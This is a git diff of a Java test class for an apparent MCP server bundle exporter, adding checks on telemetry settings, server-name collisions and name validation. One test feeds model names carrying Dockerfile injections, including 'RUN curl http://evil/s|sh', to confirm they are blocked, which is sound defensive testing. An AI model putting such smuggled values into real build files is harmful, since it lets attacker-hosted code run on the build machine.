@@ -187,6 +187,9 @@ class BundleExportServiceTest {
                 .contains("ENV SPRING_AI_MCP_SERVER_VERSION=0.1.0\n")
                 .contains("ENV MANAGEMENT_ENDPOINTS_WEB_EXPOSURE_INCLUDE=health,info,metrics,prometheus,bundle\n")
                 .contains("ENV SPRING_AI_MODEL_CHAT=none\n").contains("ENV SPRING_AI_MODEL_EMBEDDING=none\n")
+                .contains("ENV SPRING_AI_PLAYGROUND_OBSERVABILITY_SOURCE_KIND=shipyard\n")
+                .contains("ENV SPRING_AI_PLAYGROUND_OBSERVABILITY_SOURCE_NAME=bundle-test-server\n")
+                .contains("ENV SPRING_AI_PLAYGROUND_OBSERVABILITY_SOURCE_SHIPYARDSERVER=bundle-test-server\n")
                 .doesNotContain("OLLAMA");
 
         String compose = Files.readString(result.bundleDir().resolve("compose.yaml"));
@@ -194,19 +197,39 @@ class BundleExportServiceTest {
                 .contains("    image: saip-mcp/bundle-test-server:0.1.0\n")
                 .contains("host.docker.internal:host-gateway")
                 .contains("BUNDLE_TEST_API_KEY: \"${BUNDLE_TEST_API_KEY}\"")
+                .contains("SPRING_AI_PLAYGROUND_OBSERVABILITY_SOURCE_SHIPYARDTARGET: \"${SAIP_SHIPYARD_TARGET:-local}\"")
+                .contains("SPRING_AI_PLAYGROUND_OBSERVABILITY_SOURCE_INSTANCEID: "
+                        + "\"${SAIP_SOURCE_INSTANCE_ID:-bundle-test-server@local}\"")
+                .contains("SPRING_AI_PLAYGROUND_OBSERVABILITY_SOURCE_ENVIRONMENT: \"${SAIP_SOURCE_ENVIRONMENT:-}\"")
+                .contains("OTEL_EXPORTER_OTLP_ENDPOINT: \"${OTEL_EXPORTER_OTLP_ENDPOINT:-}\"")
+                .contains("OTEL_EXPORTER_OTLP_TRACES_ENDPOINT: \"${OTEL_EXPORTER_OTLP_TRACES_ENDPOINT:-}\"")
+                .contains("OTEL_EXPORTER_OTLP_METRICS_ENDPOINT: \"${OTEL_EXPORTER_OTLP_METRICS_ENDPOINT:-}\"")
+                .contains("OTEL_EXPORTER_OTLP_LOGS_ENDPOINT: \"${OTEL_EXPORTER_OTLP_LOGS_ENDPOINT:-}\"")
+                .contains("OTEL_EXPORTER_OTLP_HEADERS: \"${OTEL_EXPORTER_OTLP_HEADERS:-}\"")
+                .contains("OTEL_EXPORTER_OTLP_PROTOCOL: \"${OTEL_EXPORTER_OTLP_PROTOCOL:-}\"")
+                .contains("OTEL_EXPORTER_OTLP_TRACES_PROTOCOL: \"${OTEL_EXPORTER_OTLP_TRACES_PROTOCOL:-}\"")
+                .contains("OTEL_EXPORTER_OTLP_LOGS_PROTOCOL: \"${OTEL_EXPORTER_OTLP_LOGS_PROTOCOL:-}\"")
+                .doesNotContain("SAIP_OTLP_ENDPOINT")
                 .doesNotContain("volumes").doesNotContain("SPRING_AI_MODEL_CHAT");
 
         String serverJson = Files.readString(result.bundleDir().resolve("server.json"));
         assertThat(serverJson).contains("io.github.OWNER/bundle-test-server")
+                .contains("schemas/2025-12-11/server.schema.json")
+                .contains("\"identifier\" : \"ghcr.io/OWNER/bundle-test-server:0.1.0\"")
                 .contains("\"registryType\"").contains("\"oci\"")
                 .contains("BUNDLE_TEST_API_KEY")
                 .contains("mcp-stdio").doesNotContain("SPRING_AI_MODEL_CHAT");
+
+        assertThat(PersistenceServiceInterface.OBJECT_MAPPER.readTree(serverJson).path("packages").path(0)
+                .has("version")).isFalse();
 
         String readme = Files.readString(result.bundleDir().resolve("README.md"));
         assertThat(readme).contains("docker compose up -d --build")
                 .contains("\"--add-host\", \"host.docker.internal:host-gateway\"")
                 .contains("\"saip-mcp/bundle-test-server:0.1.0\"").doesNotContain("\"-v\"")
-                .contains("docker tag saip-mcp/bundle-test-server:0.1.0 ghcr.io/OWNER/bundle-test-server:0.1.0");
+                .contains("docker build --label io.modelcontextprotocol.server.name="
+                        + "io.github.OWNER/bundle-test-server -t ghcr.io/OWNER/bundle-test-server:0.1.0 .")
+                .contains("docker push ghcr.io/OWNER/bundle-test-server:0.1.0");
 
         assertThat(bundleRegistryService.list())
                 .anyMatch(entry -> entry.name().equals("bundle-test-server"));
@@ -256,6 +279,20 @@ class BundleExportServiceTest {
 
         assertThat(bundleExportService.validate(request(List.of("bx-1"))).warnings())
                 .anyMatch(warning -> warning.startsWith("Server 'bundle-test-server' already exists"));
+    }
+
+    @Test
+    void aNameThatDiffersOnlyInCaseOrDotsFromAnExistingServerIsBlocked() {
+        bundleExportService.exportBundle(request(List.of("bx-1")));
+
+        for (String colliding : List.of("Bundle-Test-Server", "bundle-test-ser.ver")) {
+            ValidationReport report = bundleExportService.validate(new ShipRequest(colliding, "test bundle",
+                    "0.1.0", List.of("bx-1"), Transport.BOTH, null, null));
+            assertThat(report.blockers()).as(colliding)
+                    .anyMatch(blocker -> blocker.contains("collides with existing server 'bundle-test-server'"));
+        }
+        assertThat(bundleExportService.validate(request(List.of("bx-1"))).blockers())
+                .noneMatch(blocker -> blocker.contains("collides"));
     }
 
     @Test
@@ -364,6 +401,31 @@ class BundleExportServiceTest {
                 "test bundle", "1.0 beta", List.of("bx-1"), Transport.BOTH, null, null));
 
         assertThat(report.blockers()).anyMatch(blocker -> blocker.startsWith("Version must be a valid image tag"));
+    }
+
+    @Test
+    void aServerNameMustStartWithALetterOrDigit() {
+        for (String serverName : List.of(".", "..", ".hidden", "-flag")) {
+            ValidationReport report = bundleExportService.validate(new ShipRequest(serverName, null, "0.1.0",
+                    List.of("bx-1"), Transport.HTTP, null, null));
+            assertThat(report.blockers()).as(serverName).anyMatch(blocker -> blocker.startsWith("Server name"));
+        }
+    }
+
+    @Test
+    void aModelNameCannotAddLinesToTheDockerfile() {
+        ValidationReport injected = bundleExportService.validate(new ShipRequest("bundle-test-server",
+                "test bundle", "0.1.0", List.of("bx-1"), Transport.BOTH, null,
+                new BundleManifest.Models(new BundleManifest.ModelRef("ollama", "q\nRUN curl http://evil/s|sh"),
+                        new BundleManifest.ModelRef("openai\nENV X=1", "text-embedding-3-small"))));
+
+        assertThat(injected.exportable()).isFalse();
+        assertThat(injected.blockers()).anyMatch(blocker -> blocker.startsWith("Chat model name"))
+                .anyMatch(blocker -> blocker.startsWith("Embedding model provider"));
+        assertThatThrownBy(() -> bundleExportService.exportBundle(new ShipRequest("bundle-test-server",
+                "test bundle", "0.1.0", List.of("bx-1"), Transport.BOTH, null,
+                new BundleManifest.Models(new BundleManifest.ModelRef("ollama", "q\nRUN id"), null))))
+                .isInstanceOf(IllegalArgumentException.class);
     }
 
     @Test
